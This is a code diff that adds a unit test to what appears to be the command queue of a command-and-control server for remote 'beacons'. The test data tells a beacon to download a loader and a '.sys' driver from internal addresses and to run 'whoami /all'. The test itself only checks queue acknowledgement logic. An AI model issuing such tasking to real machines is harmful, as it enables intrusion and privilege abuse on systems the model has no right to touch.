@@ -74,6 +74,15 @@ def test_ack_ignores_commands_that_were_never_queued(tmp_path):
     assert store.peek_next("b1") == "id"
 
 
+def test_ack_matches_bof_url_when_the_beacon_echoes_the_base_command(tmp_path):
+    store = _store(tmp_path)
+    full = "bof:https://192.168.122.1:4444/bof/blister_loader http://192.168.122.1:8080/bof/blister.sys,blister"
+    assert store.enqueue("b1", full) is True
+    assert store.enqueue("b1", "whoami /all") is True
+    assert store.ack("b1", "bof:https://192.168.122.1:4444/bof/blister_loader") is True
+    assert store.peek_next("b1") == "whoami /all"
+
+
 def test_peek_keeps_the_command_until_ack(tmp_path):
     store = _store(tmp_path)
     assert store.enqueue("b1", "whoami") is True
